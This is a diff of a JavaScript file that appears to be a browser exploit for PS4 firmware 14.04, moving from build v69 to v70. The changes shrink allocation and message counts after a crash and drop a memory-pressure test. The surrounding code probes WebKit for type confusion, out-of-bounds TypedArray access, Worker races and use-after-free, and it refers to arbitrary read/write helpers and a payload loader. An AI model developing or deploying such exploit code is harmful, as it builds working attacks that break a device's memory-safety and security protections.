@@ -444,10 +444,9 @@ var arw = {
     logger.debug('fake_addr=' + fake_addr);
 
 
-    // --- WORKER + WEAKREF + PROXY LENGTH CONFUSION (v69) ---
-    // v68: RC type confusion real but bounded. set() uses internal elem type (no memcpy).
-    // subarray uses proto BPE but bounds-checks against real buffer. No OOB.
-    // NEW: Workers, WeakRef UAF, Proxy length tricks for TA constructors.
+    // --- v70: LIGHTWEIGHT Worker + Proxy + RC+RAB (no heavy alloc) ---
+    // v69 crashed PS4 browser with 50MB memory pressure test.
+    // Removed Test 6 (memory pressure), reduced rapid transfer count.
     // Can @@species return undersized TypedArray for OOB?
     // Can Workers create cross-thread race conditions?
 
@@ -525,12 +524,12 @@ var arw = {
               logger.info('=== Test 3: Rapid AB transfer ===');
               try {
                 var bufs = [];
-                for (var k = 0; k < 100; k++) {
+                for (var k = 0; k < 10; k++) {
                   bufs.push(new ArrayBuffer(64));
                 }
                 var transferred = 0;
                 var failed = 0;
-                for (var k = 0; k < 100; k++) {
+                for (var k = 0; k < 10; k++) {
                   try {
                     w.postMessage({ cmd: 'alloc', size: 64 }, [bufs[k]]);
                     transferred++;
@@ -568,44 +567,24 @@ var arw = {
     })();
 
     function runRemainingTests(worker) {
-      // === Test 5: WeakRef + FinalizationRegistry UAF ===
+      // === Test 5: WeakRef + FinalizationRegistry ===
       logger.info('=== Test 5: WeakRef+FR ===');
       (function() {
         try {
-          var leaked = [];
+          var frFired = 0;
           var fr = new FinalizationRegistry(function(val) {
-            logger.info('FR callback! val=' + val);
-            leaked.push(val);
+            frFired++;
+            logger.info('FR callback! val=' + val + ' count=' + frFired);
           });
           var refs = [];
-          for (var i = 0; i < 100; i++) {
-            var obj = { idx: i, data: new ArrayBuffer(1024) };
+          for (var i = 0; i < 10; i++) {
+            var obj = { idx: i, data: new ArrayBuffer(256) };
             refs.push(new WeakRef(obj));
             fr.register(obj, 'obj_' + i);
           }
-          logger.info('WeakRef: created 100 refs');
-          // Drop strong references to force GC eligibility
-          // (can't force GC on PS4, but try memory pressure)
+          logger.info('WeakRef: created 10 refs');
+          logger.info('WeakRef: FR fires=' + frFired + ' (may fire later)');
         } catch(e) { logger.info('WeakRef err: ' + e.message.substring(0,60)); }
-      })();
-
-      // === Test 6: Memory pressure to trigger GC ===
-      logger.info('=== Test 6: Memory pressure GC ===');
-      (function() {
-        try {
-          var pressure = [];
-          var allocSize = 1024 * 1024;
-          var count = 0;
-          try {
-            for (var i = 0; i < 50; i++) {
-              pressure.push(new ArrayBuffer(allocSize));
-              count++;
-            }
-          } catch(e) {}
-          logger.info('Allocated ' + count + 'MB before pressure');
-          pressure = null; // Release to trigger GC
-          logger.info('Released pressure, GC should fire soon');
-        } catch(e) { logger.info('pressure err: ' + e.message.substring(0,60)); }
       })();
 
       // === Test 7: Proxy length confusion for TypedArray ===
@@ -696,8 +675,8 @@ var arw = {
           var received = 0;
           ch.port2.onmessage = function(e) { received++; };
 
-          // Send many messages rapidly
-          for (var i = 0; i < 1000; i++) {
+          // Send messages rapidly
+          for (var i = 0; i < 10; i++) {
             ch.port1.postMessage(i);
           }
 
@@ -713,7 +692,7 @@ var arw = {
 
           ch.port1.close();
           ch.port2.close();
-          logger.info('MC: sent 1000 messages');
+          logger.info('MC: sent 10 messages');
         } catch(e) { logger.info('test9 err: ' + e.message.substring(0,60)); }
       })();
 
@@ -923,7 +902,7 @@ var arw = {
     // Allow async tests to complete
     setTimeout(function() {
       logger.info('=== async tests done ===');
-      throw new Error('v69 Worker+WeakRef+RAB probe complete');
+      throw new Error('v70 lightweight probe complete');
     }, 3000);
   },
   view: function(addr) {
@@ -1945,7 +1924,7 @@ async function load_payload() {
 // ============================================================
 async function main() {
   logger.init();
-  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v69 ===');
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v70 ===');
 
   try {
     version.init();
